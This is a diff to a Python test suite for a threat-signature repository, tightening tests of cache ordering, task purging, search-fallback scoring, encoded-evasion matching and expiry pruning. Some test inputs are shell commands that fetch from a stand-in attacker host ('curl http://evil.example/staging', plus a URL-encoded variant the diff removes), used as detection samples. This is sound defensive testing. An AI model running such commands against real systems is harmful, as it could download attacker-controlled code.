@@ -95,7 +95,13 @@ async def test_raw_cache_returns_none_for_malformed_or_expired_rows(
 async def test_raw_cache_prefers_malicious_verdict(repo: SQLiteThreatRepository) -> None:
     now = time.time()
     async with repo.pool.connection() as conn:
-        for malicious, score, provider in ((0, 0.1, "otx"), (1, 0.9, "secondary")):
+        # Benign row deliberately has a higher score and a later expiry: only
+        # the is_malicious-first ordering can make the malicious row win.
+        rows = (
+            (0, 0.99, "otx", now + 1000),
+            (1, 0.01, "secondary", now + 100),
+        )
+        for malicious, score, provider, expires_at in rows:
             await conn.execute(
                 "INSERT INTO threat_intel_cache (indicator, indicator_type, provider, is_malicious, risk_score, payload, created_at, expires_at) "
                 "VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
@@ -107,7 +113,7 @@ async def test_raw_cache_prefers_malicious_verdict(repo: SQLiteThreatRepository)
                     score,
                     json.dumps({"malicious": malicious}),
                     now,
-                    now + 100,
+                    expires_at,
                 ),
             )
         await conn.commit()
@@ -131,6 +137,12 @@ async def test_in_flight_task_validity_and_stale_purge(
         await conn.commit()
     assert await repo.is_task_valid("fresh") is False
     assert await repo.is_task_valid("fresh") is False  # stale row was deleted
+    async with repo.pool.connection() as conn:
+        cursor = await conn.execute(
+            "SELECT COUNT(*) FROM in_flight_tasks WHERE task_id = ?", ("fresh",)
+        )
+        row = await cursor.fetchone()
+    assert row is not None and row[0] == 0
 
 
 async def test_remove_in_flight_task_is_idempotent(repo: SQLiteThreatRepository) -> None:
@@ -195,18 +207,29 @@ async def test_query_similar_signatures_uses_in_memory_cache(
     assert repo._total_queries >= 2
 
 
-async def test_query_similar_signatures_fts_fallback(
-    repo: SQLiteThreatRepository,
+@pytest.mark.parametrize(
+    ("fallback_score", "cap", "capped"),
+    [(0.3, 0.2, True), (0.2, 0.9, False)],
+)
+async def test_query_similar_signatures_fts_fallback_scoring(
+    repo: SQLiteThreatRepository, fallback_score: float, cap: float, capped: bool
 ) -> None:
+    """Score must honor both the fallback multiplier and the dynamic cap."""
     signature = _signature()
     await repo.writeSignature(signature)
     matches = await repo.querySimilarSignatures(
         "curl http://evil.example/staging",
         threshold=0.1,
-        fts_fallback_score=0.75,
-        fts_threshold_cap=0.70,
+        fts_fallback_score=fallback_score,
+        fts_threshold_cap=cap,
     )
-    assert any(m["signature_id"] == signature["signatureId"] for m in matches)
+    match = next(m for m in matches if m["signature_id"] == signature["signatureId"])
+    score = match["similarity_score"]
+    if capped:
+        assert score == pytest.approx(cap)
+    else:
+        # fallback_score binds; the BM25 scale is in [1.0, 1.5].
+        assert 0.0 < score <= fallback_score * 1.5
 
 
 async def test_find_matching_signature_increments_and_returns_best(
@@ -226,10 +249,10 @@ async def test_find_matching_signature_increments_and_returns_best(
 async def test_find_matching_signature_handles_encoded_evasion(
     repo: SQLiteThreatRepository,
 ) -> None:
-    signature = _signature(payloadPattern="curl%20http://evil.example")
+    signature = _signature(payloadPattern="EXACTDECODEDMARKER")
     await repo.writeSignature(signature)
     match = await repo.find_matching_signature(
-        "execute_shell", {"cmd": "curl%20http://evil.example"}
+        "execute_shell", {"cmd": "EXACT%44ECODEDMARKER"}
     )
     assert match is not None
     assert match["signature_id"] == signature["signatureId"]
@@ -258,21 +281,32 @@ async def test_background_task_registry_roundtrip(
 async def test_cache_metrics_counters(repo: SQLiteThreatRepository) -> None:
     await repo.record_threat_intel_cache_hit()
     await repo.record_threat_intel_cache_miss()
-    await repo.record_threat_intel_cache_metrics_batch()
+    await repo.record_threat_intel_cache_metrics_batch(hits=2, misses=3)
     metrics = await repo.get_threat_intel_cache_metrics()
-    assert metrics is not None
+    assert metrics == {"hits": 3, "misses": 4}
 
 
 async def test_prune_expired_threat_intel_removes_expired_rows(
     repo: SQLiteThreatRepository,
 ) -> None:
     past = time.time() - 100
+    now = time.time()
     async with repo.pool.connection() as conn:
-        await conn.execute(
-            "INSERT INTO threat_intel_cache (indicator, indicator_type, provider, is_malicious, risk_score, payload, created_at, expires_at) "
-            "VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
-            ("expired.example", "DOMAIN", "otx", 0, 0.0, "{}", past - 10, past),
-        )
+        for indicator, expires_at in (("expired.example", past), ("kept.example", now + 100)):
+            await conn.execute(
+                "INSERT INTO threat_intel_cache (indicator, indicator_type, provider, is_malicious, risk_score, payload, created_at, expires_at) "
+                "VALUES (?, ?, ?, ?, ?, ?, ?, ?)",
+                (indicator, "DOMAIN", "otx", 0, 0.0, "{}", now - 200, expires_at),
+            )
         await conn.commit()
-    await repo.prune_expired_threat_intel()
-    assert await repo.get_cached_threat_intel_response("expired.example", "DOMAIN") is None
+
+    assert await repo.prune_expired_threat_intel() == 1
+
+    async with repo.pool.connection() as conn:
+        for indicator, expected in (("expired.example", 0), ("kept.example", 1)):
+            cursor = await conn.execute(
+                "SELECT COUNT(*) FROM threat_intel_cache WHERE indicator = ?",
+                (indicator,),
+            )
+            row = await cursor.fetchone()
+            assert row is not None and row[0] == expected
